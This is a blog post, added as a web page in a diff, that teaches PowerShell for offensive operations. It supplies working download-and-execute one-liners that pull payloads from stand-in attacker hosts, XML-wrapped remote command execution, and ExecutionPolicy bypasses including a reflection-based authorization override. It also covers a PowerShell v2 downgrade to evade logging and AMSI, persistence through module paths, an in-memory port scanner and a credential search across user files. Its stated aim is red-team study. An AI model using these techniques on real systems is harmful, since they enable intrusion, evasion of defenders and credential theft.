@@ -1,0 +1,602 @@
+<!DOCTYPE html>
+<html lang="en-US">
+  <head>
+    <meta charset='utf-8'>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="/assets/css/style.css?v=">
+    <!-- start custom head snippets, customize with your own _includes/head-custom.html file -->
+
+<!-- Setup theme-color -->
+<!-- start theme color meta headers -->
+<meta name="theme-color" content="#151515">
+<meta name="msapplication-navbutton-color" content="#151515">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+<!-- end theme color meta headers -->
+
+<!-- end custom head snippets -->
+
+<title>PowerShell for Offensive Operations: A Technical Primer | M1racle</title>
+<meta name="generator" content="Jekyll v4.4.1" />
+<meta property="og:title" content="PowerShell for Offensive Operations: A Technical Primer" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="A technical deep dive into PowerShell as an offensive tool: cmdlets, the pipeline, modules, .NET object instantiation, fileless execution, XML-based payload delivery, and ExecutionPolicy bypass." />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:title" content="PowerShell for Offensive Operations: A Technical Primer" />
+    <style>
+      #main_content p {
+        text-align: justify;
+        text-justify: inter-word;
+      }
+      #main_content pre {
+        background-color: #151515;
+        color: #e6e6e6;
+        padding: 12px 16px;
+        border-radius: 6px;
+        overflow-x: auto;
+        font-size: 0.85em;
+        line-height: 1.45;
+      }
+      #main_content pre code {
+        background-color: transparent;
+        color: inherit;
+        padding: 0;
+        font-size: inherit;
+      }
+      #main_content code {
+        background-color: #2a2a2a;
+        color: #f0f0f0;
+        padding: 2px 5px;
+        border-radius: 3px;
+        font-size: 0.9em;
+      }
+      #main_content table {
+        border-collapse: collapse;
+        width: 100%;
+        margin: 16px 0;
+      }
+      #main_content table th,
+      #main_content table td {
+        border: 1px solid #444;
+        padding: 8px 12px;
+        text-align: left;
+      }
+      #main_content table th {
+        background-color: #2a2a2a;
+        color: #f0f0f0;
+      }
+      #main_content blockquote {
+        border-left: 4px solid #555;
+        margin: 16px 0;
+        padding: 8px 16px;
+        color: #b0b0b0;
+        font-style: italic;
+      }
+    </style>
+  </head>
+
+  <body>
+
+    <header>
+      <div class="container">
+        <a id="a-title" href="/">
+          <h1>M1racle</h1>
+        </a>
+        <h2>The Hacker files</h2>
+      </div>
+    </header>
+
+    <div class="container">
+      <section id="main_content">
+
+        <h1 id="powershell-for-offensive-operations">PowerShell for Offensive Operations: A Technical Primer</h1>
+
+        <h2 id="introduction">Introduction</h2>
+
+        <p>PowerShell is not merely a scripting language for system administrators. It is one of the most versatile offensive tools available in a Windows environment. Since its integration into Windows 7 and Server 2008 R2, PowerShell has provided unprecedented access to nearly every facet of the operating system, including Active Directory environments. Its native presence means that, in most organizations, its execution is neither flagged as malicious nor closely monitored. This is precisely why we study it.</p>
+
+        <p>I have had people tell me that "PowerShell is just a fancy command prompt." That assessment could not be more wrong, and I will demonstrate why throughout this article. PowerShell is a fully-fledged .NET-based scripting environment with access to the Component Object Model (COM), Windows Management Instrumentation (WMI), and the entire .NET framework. It can download and execute scripts directly from memory, making it exceptionally stealthy. It can invoke Windows API calls and DLL functions directly. It can bypass file allowlist implementations by executing standard system commands through the CLI. And, critically, it reduces the likelihood of detection by defense mechanisms during post-exploitation.</p>
+
+        <p>In 2016, Microsoft open-sourced PowerShell and made it available across Linux distributions, macOS, and even Docker images. But our focus here is on the Windows environment, where PowerShell remains a native, trusted component.</p>
+
+        <h2 id="what-is-powershell-really">What Is PowerShell, Really?</h2>
+
+        <p>PowerShell is a command-line interpreter and task-oriented scripting environment built on the .NET framework. It provides access to COM and WMI, creating numerous possibilities for persistence and information gathering. Most of the time, we work with <code>.ps1</code> scripts or invoke cmdlets directly.</p>
+
+        <p>A <strong>cmdlet</strong> (pronounced "command-let") is a predefined function following a Verb-Noun naming convention. You can create your own cmdlets and call them within a session. The major versions:</p>
+
+        <table>
+          <thead>
+            <tr><th>Version</th><th>Release</th></tr>
+          </thead>
+          <tbody>
+            <tr><td>v1.0</td><td>November 2006</td></tr>
+            <tr><td>v2.0</td><td>October 2009</td></tr>
+            <tr><td>v5.0</td><td>February 2016</td></tr>
+            <tr><td>v7.0</td><td>March 2020</td></tr>
+          </tbody>
+        </table>
+
+        <p>Starting with version 5.0, Microsoft implemented various protections including Logging and Constrained Language Mode. We will discuss evasion techniques in the next article. For now, understand that these protections exist and are not trivial to bypass.</p>
+
+        <h2 id="the-powershell-cli">The PowerShell CLI</h2>
+
+        <p>Familiarize yourself with the Command Line Interface. It provides native access to cmdlets, modules, functions, and resources, while allowing interactive creation of tasks, functions, and variables.</p>
+
+        <p>First, verify the process architecture:</p>
+
+        <pre><code>[Environment]::Is64BitProcess</code></pre>
+
+        <p>Returns <code>True</code> for 64-bit, <code>False</code> for 32-bit. This matters because running the 32-bit PowerShell on a 64-bit system can bypass certain security controls and access different registry hives. Specifically, the <code>Wow6432Node</code> registry redirection, which often contains legacy configurations and weaker security settings.</p>
+
+        <p>If you type <code>powershell</code> inside an existing PowerShell terminal, you are just spawning another instance within that same terminal. And if you need the manual:</p>
+
+        <pre><code>powershell /?</code></pre>
+
+        <p>This displays the help—equivalent to <code>man</code> on Linux.</p>
+
+        <h3 id="features-that-matter">Features That Matter</h3>
+
+        <p>PowerShell allows abbreviation of parameters and arguments, provided the abbreviation is unambiguous and unique. The parsing is case-insensitive:</p>
+
+        <pre><code>powershell -executionpolicy bypass .\script.ps1
+powershell -ep bypass .\script.ps1
+powershell -ex bypass .\script.ps1</code></pre>
+
+        <p>All three are identical. More examples:</p>
+
+        <pre><code>powershell.exe -ep Bypass
+powershell.exe -ex by</code></pre>
+
+        <pre><code>powershell.exe -W h          # WindowStyle Hidden
+powershell.exe -Wi hi</code></pre>
+
+        <pre><code>powershell.exe -enco         # EncodedCommand
+powershell.exe -ec</code></pre>
+
+        <p>The <code>-WindowStyle Hidden</code> flag is particularly valuable because it prevents the console window from appearing on the user's desktop, which reduces the chance of visual detection during interactive sessions. Combined with <code>-NoProfile</code> and <code>-NonInteractive</code>, you can achieve a silent execution context:</p>
+
+        <pre><code>powershell.exe -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -File .\payload.ps1</code></pre>
+
+        <p>TAB completion works for commands, parameters, filesystem paths, and registry keys. But the command must be spelled correctly to start:</p>
+
+        <pre><code>Get-H&lt;tab&gt;</code></pre>
+
+        <h2 id="get-command-your-reconnaissance-starting-point">Get-Command: Your Reconnaissance Starting Point</h2>
+
+        <p><code>Get-Command</code> lists all available cmdlets, functions, applications, and aliases. You can filter by string, verb, or noun:</p>
+
+        <pre><code>Get-Command
+Get-Command get*
+Get-Command set*
+Get-Command *-acl*
+Get-Command *Host
+Get-Command *t-Ho*</code></pre>
+
+        <p>Common verbs to know: <code>Get-</code>, <code>Set-</code>, <code>New-</code>, <code>Invoke-</code>, <code>Find-</code>, <code>Read-</code>.</p>
+
+        <p>The real power of <code>Get-Command</code> lies in its filtering capabilities. When you land on a target and need to understand what the system can do, you enumerate the attack surface:</p>
+
+        <pre><code>Get-Command -CommandType Cmdlet | Measure-Object
+Get-Command -Module Microsoft.PowerShell.Management
+Get-Command -ParameterName ComputerName</code></pre>
+
+        <p>That last one is particularly useful: it finds every cmdlet that accepts a <code>-ComputerName</code> parameter, which gives you a list of commands capable of remote execution. This is reconnaissance at the language level.</p>
+
+        <p>For example, to enumerate all cmdlets associated with "Process":</p>
+
+        <pre><code>Get-Command -Noun Process</code></pre>
+
+        <p>Output:</p>
+
+        <pre><code>CommandType     Name                                               Version    Source
+-----------     ----                                               -------    ------
+Cmdlet          Debug-Process                                      3.1.0.0    Microsoft.PowerShell.Management
+Cmdlet          Get-Process                                        3.1.0.0    Microsoft.PowerShell.Management
+Cmdlet          Start-Process                                      3.1.0.0    Microsoft.PowerShell.Management
+Cmdlet          Stop-Process                                       3.1.0.0    Microsoft.PowerShell.Management
+Cmdlet          Wait-Process                                       3.1.0.0    Microsoft.PowerShell.Management</code></pre>
+
+        <p>Count them programmatically:</p>
+
+        <pre><code>(Get-Command -Noun Process).Count
+# 5</code></pre>
+
+        <p>Or count all cmdlets with the verb "Set":</p>
+
+        <pre><code>(Get-Command -Verb Set).Count
+# 252</code></pre>
+
+        <p>Yes, 252. And someone told me PowerShell was "limited." I will let that sink in.</p>
+
+        <h2 id="aliases-the-unix-bridge">Aliases: The Unix Bridge</h2>
+
+        <p>Microsoft deliberately added aliases mimicking Unix/Linux commands, making PowerShell far more attractive to those of us coming from that world:</p>
+
+        <pre><code>Get-ChildItem  = ls, dir, gci
+Copy-Item      = cp, copy, cpi
+Get-Content    = cat, type, gc
+Get-Help       = man, help
+Get-Process    = ps, gps</code></pre>
+
+        <p>Enumerate all aliases:</p>
+
+        <pre><code>Get-Alias</code></pre>
+
+        <p>Aliases are not merely convenience—they are operational security. A command line containing <code>ls</code> instead of <code>Get-ChildItem</code> may evade naive string-based detection rules that look for suspicious PowerShell cmdlets. This is a primitive form of obfuscation, but it works against poorly tuned signatures.</p>
+
+        <h2 id="get-help-documentation-is-your-friend">Get-Help: Documentation Is Your Friend</h2>
+
+        <p>PowerShell is exceptionally well-documented. <code>Get-Help</code> is the equivalent of <code>man</code>:</p>
+
+        <pre><code>Get-Help Get-Help
+Get-Help Get-Help -Examples
+Get-Help Get-Help -Online
+Get-Help Get-Help -Detailed
+Get-Help Get-Help -Full</code></pre>
+
+        <p>You can also use <code>-?</code> on any cmdlet:</p>
+
+        <pre><code>Get-Process -?</code></pre>
+
+        <p>And when you need to inspect the methods and properties of an object:</p>
+
+        <pre><code>Get-Member
+Get-Process | Get-Member -MemberType Method</code></pre>
+
+        <p><code>Get-Member</code> is indispensable during live operations. When you pipe an object into it, you discover exactly what methods and properties are available—methods you can invoke directly for offensive purposes. For instance, discovering that a <code>Process</code> object has a <code>Kill()</code> method means you can terminate processes programmatically without relying on <code>Stop-Process</code>, which may be monitored.</p>
+
+        <h2 id="the-pipeline-where-powershell-shines">The Pipeline: Where PowerShell Shines</h2>
+
+        <p>The pipeline is not just text: it passes objects. This is fundamentally different from Unix pipes, and it is what makes PowerShell so powerful. Each cmdlet in the pipeline receives a fully-formed .NET object with properties and methods intact, rather than a stream of bytes that must be parsed.</p>
+
+        <pre><code>ls | Format-List -Property FullName, Length
+ls | Format-List -Property Name, ID, StartTime
+ls | Format-List -Property *</code></pre>
+
+        <p>Mathematical operations across arrays:</p>
+
+        <pre><code>100, 200, 500 | % {$_ * 50}</code></pre>
+
+        <p>Kill processes by name:</p>
+
+        <pre><code>ps -name Chrome | % {Stop-Process $_}</code></pre>
+
+        <p>Filter by property:</p>
+
+        <pre><code>ps | Where-Object {$_.PriorityClass -eq "Normal"}
+ps | ? -Property PriorityClass -eq -Value "Normal"
+Get-Service | ? {$_.Status -eq "Running"}</code></pre>
+
+        <p>Select specific properties:</p>
+
+        <pre><code>Get-Service dhcp | Select ServiceName, CanPauseAndContinue, DisplayName
+ps Explorer | Select-Object -Prop ProcessName -ExpandProp Modules | fl</code></pre>
+
+        <p>The <code>-ExpandProperty</code> parameter deserves special attention. When you <code>Select-Object -ExpandProperty Modules</code> on a process, you are not just selecting a column—you are extracting the actual <code>Modules</code> collection and flattening it into the pipeline. This lets you enumerate every DLL loaded by a process, which is invaluable for identifying security products, injected libraries, or interesting attack surfaces:</p>
+
+        <pre><code>Get-Process lsass | Select-Object -ExpandProperty Modules | Select-Object ModuleName, FileName</code></pre>
+
+        <p>Sort and take the top memory consumers:</p>
+
+        <pre><code>ps | Sort-Object -Property WS | Select-Object -Last 5</code></pre>
+
+        <p>Deduplicate:</p>
+
+        <pre><code>"a","b","c","d","a","d","e","e" | Select-Object -Unique</code></pre>
+
+        <p>Skip lines in a file:</p>
+
+        <pre><code>Get-Content arquivo.txt | Select-Object -Skip 1</code></pre>
+
+        <p>Search for patterns:</p>
+
+        <pre><code>Select-String -Path c:\users\user\Documents\*.txt -Pattern pass*
+ls -r C:\users\user\Documents -File *.txt | %{ sls -Path $_ -Pattern pass* }</code></pre>
+
+        <p><code>Select-String</code> (alias <code>sls</code>) is the PowerShell equivalent of <code>grep</code>, but it returns <code>MatchInfo</code> objects with rich properties like <code>LineNumber</code>, <code>Filename</code>, and <code>Matches</code>. During post-exploitation, recursively searching for credentials in text files is a common objective, and this pipeline accomplishes it efficiently.</p>
+
+        <h2 id="modules-reusability-and-abstraction">Modules: Reusability and Abstraction</h2>
+
+        <p>A module is a set of related functionalities grouped into a file—typically <code>.psm1</code>—or a directory. Modules can contain scripts, binary modules, manifests, or dynamic modules created via <code>New-Module</code>. Their primary purpose is reuse and abstraction of repetitive tasks, following object-oriented principles.</p>
+
+        <p>Enumerate imported and available modules:</p>
+
+        <pre><code>Get-Module
+Get-Module -ListAvailable</code></pre>
+
+        <p>Import a module:</p>
+
+        <pre><code>Import-Module C:\users\user\Documents\script.psm1</code></pre>
+
+        <p>Or use <strong>dot-sourcing</strong>, which loads all modules, functions, and cmdlets into the current session:</p>
+
+        <pre><code>. C:\users\user\Documents\script.ps1</code></pre>
+
+        <p>The difference between <code>Import-Module</code> and dot-sourcing is subtle but important. <code>Import-Module</code> creates a new module scope—functions and variables defined in the module are isolated unless explicitly exported. Dot-sourcing executes the script in the current scope, meaning every function and variable becomes immediately available in your session. For offensive scripts that rely on shared state or need to modify the caller's environment, dot-sourcing is often the correct choice.</p>
+
+        <p>Inspect the module path environment variable:</p>
+
+        <pre><code>$Env:PSModulePath</code></pre>
+
+        <p>Any script placed in these paths is automatically loaded by PowerShell and can be executed natively. To persist a module, create a directory with the module name in one of these paths, place the module file inside, and import it. This is a persistence technique: by writing a malicious module into a trusted <code>PSModulePath</code> directory, you can ensure it loads automatically in future sessions without any explicit import command.</p>
+
+        <p>List commands from a specific module:</p>
+
+        <pre><code>Get-Command -Module ModuleName</code></pre>
+
+        <p>There are numerous offensive modules available out there. Feel free to try any of them for yourself.</p>
+
+        <h2 id="new-object-creating-net-and-com-objects">New-Object: Creating .NET and COM Objects</h2>
+
+        <p>An object is a class containing methods, properties, and attributes. PowerShell lets you instantiate .NET classes and COM objects (via ProgID), dramatically expanding your capabilities.</p>
+
+        <p>Consider <code>System.Net.WebClient</code>:</p>
+
+        <pre><code>$clienteweb = New-Object System.Net.WebClient
+$payload    = "https://attacker.com/payload.exe"
+$caminho    = "C:\ProgramData\wmlc.exe"
+$clienteweb.DownloadFile($payload, $caminho)</code></pre>
+
+        <p>Breaking this down:</p>
+
+        <pre><code>$clienteweb = New-Object System.Net.WebClient</code></pre>
+
+        <p>Instantiates a WebClient object into a variable.</p>
+
+        <pre><code>$payload = "https://attacker.com/payload.exe"</code></pre>
+
+        <p>Stores the URL of the file to download.</p>
+
+        <pre><code>$caminho = "C:\ProgramData\wmlc.exe"</code></pre>
+
+        <p>Stores the destination path. <code>C:\ProgramData</code> is often writable by standard users and is frequently excluded from antivirus real-time scanning—a detail worth remembering.</p>
+
+        <pre><code>$clienteweb.DownloadFile($payload, $caminho)</code></pre>
+
+        <p>Executes the download.</p>
+
+        <p>This is <strong>Living off the Land</strong>—using native system resources to evade antivirus, EDR, and application allowlists. The <a href="https://lolbas-project.github.io/">LOLBAS Project</a> is an excellent compendium of such binaries (<code>certutil</code>, <code>bitsadmin</code>, etc.).</p>
+
+        <p>But <code>New-Object</code> is not limited to <code>WebClient</code>. You can instantiate <code>System.Diagnostics.Process</code> to spawn processes with fine-grained control over window style and credentials:</p>
+
+        <pre><code>$proc = New-Object System.Diagnostics.Process
+$proc.StartInfo.FileName = "cmd.exe"
+$proc.StartInfo.Arguments = "/c whoami"
+$proc.StartInfo.WindowStyle = "Hidden"
+$proc.StartInfo.CreateNoWindow = $true
+$proc.Start()</code></pre>
+
+        <p>This bypasses <code>Start-Process</code> entirely, which may be monitored by EDR solutions. The <code>CreateNoWindow</code> property, combined with <code>WindowStyle Hidden</code>, ensures the process runs silently. You can also set <code>StartInfo.UserName</code> and <code>StartInfo.Password</code> to execute as another user—provided you have the credentials—without ever invoking <code>runas.exe</code>.</p>
+
+        <h2 id="fileless-attacks">Fileless Attacks</h2>
+
+        <p>Fileless attacks require no disk writes, leave minimal traces, and evade antivirus and EDR detection. We work with reflection and memory.</p>
+
+        <p>There are two primary methods for downloading and executing code in PowerShell:</p>
+
+        <ol>
+          <li>Download the code (executable or script) to disk, then execute it.</li>
+          <li>Download and execute directly in memory, within the PowerShell process itself, never touching disk. This is the fileless attack, and it is exceptionally difficult to forensically identify.</li>
+        </ol>
+
+        <p>The second method is preferred whenever possible. Disk artifacts are the primary forensic evidence investigators rely upon. When nothing touches disk, incident responders must rely on memory forensics and network logs—both of which are far less commonly collected and analyzed in most organizations.</p>
+
+        <h3 id="invoke-expression">Invoke-Expression</h3>
+
+        <p><code>Invoke-Expression</code> (alias <code>iex</code>) evaluates and executes a string as a command:</p>
+
+        <pre><code>Invoke-Expression -Command "command"</code></pre>
+
+        <p>Yes, it is a command that executes another command. But more precisely, it evaluates a string passed by the user and executes it as a command. If you submit the same string in the terminal, it is merely echoed.</p>
+
+        <pre><code>Invoke-Expression -Command (Get-Content .\teste.txt)</code></pre>
+
+        <p>The <code>-Command</code> parameter accepts a string. This means you can build that string dynamically—concatenating fragments, decoding Base64, or pulling it from a remote source. And from there, <code>iex</code> will execute the result as though it were typed at the prompt. This is the foundation of nearly every PowerShell fileless technique.</p>
+
+        <p>Consider a practical example: reading a script from a remote URL and executing it without ever writing to disk:</p>
+
+        <pre><code>$response = Invoke-WebRequest -Uri "https://attacker.com/task.ps1" -UseBasicParsing
+Invoke-Expression $response.Content</code></pre>
+
+        <p><code>Invoke-WebRequest</code> returns an object whose <code>Content</code> property contains the raw response body as a string. <code>Invoke-Expression</code> then executes it. At no point does the script touch the filesystem.</p>
+
+        <h3 id="net-webclient-downloadstring">Net.WebClient.DownloadString</h3>
+
+        <p>This method downloads the requested resource as a string:</p>
+
+        <pre><code>(New-Object Net.WebClient).DownloadString("http://host/file")</code></pre>
+
+        <p>Combine the download method with the execution cmdlet:</p>
+
+        <pre><code>iex (New-Object Net.WebClient).DownloadString("http://attacker/payload")</code></pre>
+
+        <p>From <code>cmd.exe</code>, use single quotes instead of double:</p>
+
+        <pre><code>powershell iex (New-Object Net.WebClient).DownloadString('http://attacker/payload')</code></pre>
+
+        <p>Or with variables:</p>
+
+        <pre><code>$downloader = New-Object System.Net.WebClient
+$payload    = "https://attacker.com/anyscript.ps1"
+$command    = $downloader.DownloadString($payload)
+Invoke-Expression $comando</code></pre>
+
+        <p>This downloads and executes <code>script.ps1</code> directly in memory.</p>
+
+        <p>Why <code>DownloadString</code> rather than <code>DownloadFile</code>? Because <code>DownloadString</code> returns the content as a .NET <code>String</code> object in memory. <code>DownloadFile</code> writes to disk. The former is fileless; the latter is not. When you combine <code>DownloadString</code> with <code>Invoke-Expression</code>, the entire attack chain—from network request to code execution—occurs within the PowerShell process's memory space. No file is created, no registry key is modified, and no event log entry records the script's content.</p>
+
+        <h3 id="system-xml-xmldocument">System.Xml.XmlDocument</h3>
+
+        <p>The <code>System.Xml.XmlDocument</code> class reads a file or text into an XML document object. You can execute commands provided by documents common in internet traffic. Combined with HTTPS requests, this is an excellent way to evade security mechanisms, because XML is a ubiquitous data format that rarely raises suspicion.</p>
+
+        <p>The technique works by structuring your payload as an XML document where specific nodes contain the commands to execute. Because the commands are buried inside an XML structure, simple string-matching detection rules—which look for patterns like <code>Invoke-Expression</code> or <code>IEX</code> at the start of a line—will not trigger. The XML parser extracts the content, and then you execute it explicitly.</p>
+
+        <p>First, create an XML file with the desired structure. Note that the node names are arbitrary—you can use any valid XML element names:</p>
+
+        <pre><code>&lt;?xml version="1.0"?&gt;
+&lt;configuration&gt;
+  &lt;settings&gt;
+    &lt;task id="1"&gt;Set-ExecutionPolicy Bypass -Force -Scope Process&lt;/task&gt;
+    &lt;task id="2"&gt;$env:COMPUTERNAME; whoami /priv&lt;/task&gt;
+    &lt;task id="3"&gt;Get-ChildItem C:\Users -Directory | Select-Object Name&lt;/task&gt;
+  &lt;/settings&gt;
+&lt;/configuration&gt;</code></pre>
+
+        <p>Then instantiate the class, load the document, and execute the nodes:</p>
+
+        <pre><code>$xml = New-Object System.Xml.XmlDocument
+$xml.Load("https://attacker.com/config.xml")
+$xml.configuration.settings.task | ForEach-Object { Invoke-Expression $_.InnerText }</code></pre>
+
+        <p>The <code>InnerText</code> property extracts the text content of each <code>&lt;task&gt;</code> element. Piping the collection into <code>ForEach-Object</code> and calling <code>Invoke-Expression</code> on each <code>InnerText</code> executes every command sequentially. This is more elegant than hardcoding node paths, and it scales—you can add as many <code>&lt;task&gt;</code> elements as you need.</p>
+
+        <p>An alternative approach uses XPath queries for more complex document structures:</p>
+
+        <pre><code>$xml = New-Object System.Xml.XmlDocument
+$xml.Load("https://attacker.com/config.xml")
+$xml.SelectNodes("//task") | ForEach-Object { Invoke-Expression $_.'#text' }</code></pre>
+
+        <p><code>SelectNodes</code> with an XPath expression (<code>//task</code> selects all <code>&lt;task&gt;</code> elements at any depth) returns an <code>XmlNodeList</code>. Iterating over it and accessing the <code>#text</code> property yields the inner text. This is more robust when the XML structure is deep or variable.</p>
+
+        <p>The operational advantage here is significant. Network defenders inspecting HTTPS traffic see a request for an XML file—a completely normal occurrence in enterprise environments. The response is valid XML. Nothing about the network traffic screams "malicious." Only when the PowerShell process parses the XML and extracts the <code>&lt;task&gt;</code> contents does the payload reveal itself—and by then, execution has already occurred.</p>
+
+        <h2 id="bypassing-executionpolicy">Bypassing ExecutionPolicy</h2>
+
+        <p>ExecutionPolicy is not a security boundary—it is a safety feature designed to prevent accidental script execution, not to stop a determined attacker. Microsoft themselves have stated this repeatedly. Nevertheless, understanding the bypass techniques is essential.</p>
+
+        <p>The most straightforward approach:</p>
+
+        <pre><code>powershell -ExecutionPolicy Bypass .\script.ps1</code></pre>
+
+        <p>Piping content into PowerShell bypasses the policy entirely because the input is treated as interactive commands, not a script file:</p>
+
+        <pre><code>Echo 'Write-Host "Policy bypassed"; Get-Host;' | powershell -noprofile -</code></pre>
+
+        <pre><code>Get-Content .\script.ps1 | powershell -noprofile -</code></pre>
+
+        <p><code>Invoke-Command</code> with a script block also bypasses file-based policy enforcement:</p>
+
+        <pre><code>Invoke-Command -ScriptBlock {Write-Host "Policy bypassed"; Get-Host}</code></pre>
+
+        <p>Setting the policy at process scope affects only the current session:</p>
+
+        <pre><code>Set-ExecutionPolicy Bypass -Force -Scope Process</code></pre>
+
+        <p>At user scope, it persists for the current user:</p>
+
+        <pre><code>Set-ExecutionPolicy Bypass -Force -Scope CurrentUser</code></pre>
+
+        <p>And the in-memory bypass via reflection, arguably the most elegant, as it requires no policy modification at all:</p>
+
+        <pre><code>($bpexec = $executioncontext.gettype().getfield("_context","nonpublic,instance").getvalue($executioncontext)).gettype().getfield("_authorizationManager","nonpublic,instance").setvalue($bpexec, (new-object System.Management.Automation.AuthorizationManager "Microsoft.PowerShell"))</code></pre>
+
+        <p>This reflection technique accesses the internal <code>_context</code> field of the <code>ExecutionContext</code> object, retrieves the <code>_authorizationManager</code> field, and replaces it with a new <code>AuthorizationManager</code> instance that unconditionally permits execution. No registry key is modified, no policy is changed. The authorization check is simply subverted at runtime within the current process.</p>
+
+        <p>Encoded commands provide another layer of obfuscation. The <code>-EncodedCommand</code> parameter accepts a Base64-encoded UTF-16LE string:</p>
+
+        <pre><code>$encCmd = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes("Get-Host"))
+powershell -EncodedCommand $encCmd</code></pre>
+
+        <p>The encoding serves two purposes: it evades command-line logging that captures raw arguments, and it avoids quoting issues when passing complex commands through multiple layers of shells. Note that <code>[System.Text.Encoding]::Unicode</code> in .NET is UTF-16LE, which is what <code>-EncodedCommand</code> expects. Using <code>UTF8</code> will produce a string that PowerShell cannot decode.</p>
+
+        <p>Version-specific execution can downgrade to PowerShell v2, which lacks many of the logging and security features introduced in later versions:</p>
+
+        <pre><code>powershell -Version 2
+$PSVersionTable</code></pre>
+
+        <p>If PowerShell v2 is installed, and on many legacy systems it still is, downgrading to it disables script block logging, transcription, and AMSI integration. This is a devastatingly simple evasion technique that relies entirely on the target's failure to remove an obsolete component.</p>
+
+        <h2 id="practical-applications-beyond-the-basics">Practical Applications: Beyond the Basics</h2>
+
+        <p>Let us move beyond isolated commands and examine how these primitives combine into operational techniques.</p>
+
+        <h3 id="process-discovery-and-memory-analysis">Process Discovery and Memory Analysis</h3>
+
+        <p>The fourth process consuming the most working set memory:</p>
+
+        <pre><code>Get-Process | Sort-Object WorkingSet -Descending | Select-Object -Index 3</code></pre>
+
+        <p>Output:</p>
+
+        <pre><code>Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
+-------  ------    -----      -----     ------     --  -- -----------
+   2888     111   331272     239264     717,80  19000   1 chrome</code></pre>
+
+        <p><code>Select-Object -Index 3</code> retrieves the fourth element (zero-indexed). This is useful for triage: identifying which processes are consuming the most memory often reveals browsers, productivity applications, or—in some cases—security tools that you may need to account for.</p>
+
+        <h3 id="network-reconnaissance-with-tcpclient">Network Reconnaissance with TcpClient</h3>
+
+        <p>Here is a scenario I have run into more than once: you land on a Windows host during a red team engagement, and the environment is locked down tight. No Nmap. No netcat. No compiled binaries you can drop without tripping EDR. Maybe the host has restricted egress filtering, or maybe you simply cannot risk pulling tools from the internet. In a situation like that, you do not sit around waiting for a scanner to materialize. You will need scan by hand, using what the operating system already gives you. That is what separates a red teamer from someone who only knows how to run tools.</p>
+
+        <p>PowerShell ships with access to the entire .NET framework, and the .NET framework gives you <code>System.Net.Sockets.TcpClient</code>, a class designed for TCP connections. We can abuse it to build a functional port scanner entirely in memory, with no external dependencies and no disk artifacts. The only thing standing between you and network reconnaissance is a few lines of PowerShell.</p>
+
+        <p>Here is a basic port scanner using <code>Net.Sockets.TcpClient</code>:</p>
+
+        <pre><code>$target = "127.0.0.1"
+1..1024 | ForEach-Object {
+    $client = New-Object Net.Sockets.TcpClient
+    try {
+        $async = $client.BeginConnect($target, $_)
+        if ($async.AsyncWaitHandle.WaitOne(100, $false) -and $client.Connected) {
+            Write-Host "[+] Port $_ open" -ForegroundColor Green
+        }
+    } catch {
+        # Connection refused or timed out
+    } finally {
+        $client.Close()
+    }
+}</code></pre>
+
+        <p>This uses asynchronous connection attempts with a 100-millisecond timeout. <code>BeginConnect</code> initiates the connection without blocking, and <code>AsyncWaitHandle.WaitOne</code> waits for completion with a timeout. If the connection succeeds and <code>Connected</code> is <code>True</code>, the port is open. The <code>finally</code> block ensures the socket is closed regardless of outcome, preventing handle leaks during large scans.</p>
+
+        <p>For a more efficient approach using <code>ConnectAsync</code>:</p>
+
+        <pre><code>$target = "127.0.0.1"
+1..1024 | ForEach-Object {
+    $client = New-Object Net.Sockets.TcpClient
+    try {
+        if ($client.ConnectAsync($target, $_).Wait(100) -and $client.Connected) {
+            Write-Host "[+] Port $_ open" -ForegroundColor Green
+        }
+    } catch {} finally { $client.Close() }
+}</code></pre>
+
+        <p><code>ConnectAsync</code> returns a <code>Task</code> object, and <code>.Wait(100)</code> blocks for up to 100 milliseconds. This is cleaner than the <code>BeginConnect</code>/<code>AsyncWaitHandle</code> pattern, but functionally equivalent. Both approaches avoid the default TCP timeout, which can be 20 seconds or more, something unacceptable when scanning 1024 ports.</p>
+
+        <h3 id="remote-script-execution">Remote Script Execution</h3>
+
+        <p>Downloading and executing a script from a remote source:</p>
+
+        <pre><code>$url = "https://raw.githubusercontent.com/anyuser/repo/main/anyscript.ps1"
+$wc = New-Object System.Net.WebClient
+Invoke-Expression $wc.DownloadString($url)</code></pre>
+
+        <p>Did it work? If not, check your execution policy, network restrictions, or whether the script requires parameters. If the target has AMSI enabled and the script contains known-malicious signatures, the download may succeed but execution will be blocked. This is where the evasion techniques in the next article become relevant.</p>
+
+        <h3 id="credential-hunting-in-files">Credential Hunting in Files</h3>
+
+        <p>Recursively searching for password-like strings:</p>
+
+        <pre><code>Get-ChildItem -Path C:\Users -Recurse -Include *.txt,*.xml,*.config,*.ini -ErrorAction SilentlyContinue |
+    Select-String -Pattern "password|passwd|pwd|secret|token" -ErrorAction SilentlyContinue |
+    Select-Object Path, LineNumber, Line</code></pre>
+
+        <p><code>-ErrorAction SilentlyContinue</code> suppresses access-denied errors that would otherwise flood the output when traversing directories the current user cannot read. <code>Select-String</code> returns <code>MatchInfo</code> objects with <code>Path</code>, <code>LineNumber</code>, and <code>Line</code> properties, giving you exact locations for further investigation. This is a foundational credential-hunting technique—simple, effective, and entirely native to PowerShell.</p>
+
+        <h2 id="conclusion">Conclusion</h2>
+
+        <p>PowerShell is a formidable offensive tool. Its native presence, deep integration with .NET, COM, and WMI, and its ability to execute entirely in memory make it indispensable for post-exploitation. The techniques covered here, like pipeline manipulation, module importation, object instantiation, fileless download and execution, XML-based payload delivery, and execution policy bypass form the foundation of PowerShell tradecraft.</p>
+
+        <p>If someone ever tells you PowerShell is "just a command prompt," you now have fucking 252 reasons to disagree.</p>
+
+        <p>In the next article, we will dive into <strong>evasion techniques using PowerShell</strong>,covering user-agent spoofing to blend with legitimate browser traffic, proxy-aware downloads that traverse corporate infrastructure without raising alarms, obfuscation with tools like Invoke-Obfuscation, and more. Stay tuned.</p>
+
+        <p><em>Next: Offensive PowerShell: Evasion Techniques.</em></p>
+
+        <p><a href="./">← back to home</a></p>
+
+      </section>
+    </div>
+  </body>
+</html>
